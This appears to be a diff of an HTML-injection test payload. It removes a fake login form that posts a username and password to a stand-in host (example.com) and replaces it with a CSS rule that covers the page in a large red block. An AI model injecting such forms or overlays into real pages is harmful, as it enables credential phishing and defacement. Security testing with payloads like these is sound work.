@@ -1,11 +1,1 @@
-<h1>This action requires you to login:</h1>
-</br>
-<form action="https://example.com/action_page.php">
-  Username: <input type="text" name="user">
-  </br>
-  </br>
-  Password: <input type="text" name="password">
-  </br>
-  </br>
-  <input type="submit" style="border:none;padding:10px 20px;background:#41af1c;color:#fff;">
-</form>
+div{background:red;left:0;margin:0;padding:100px 200px;color:#fff;font-size:6em;}. Payload
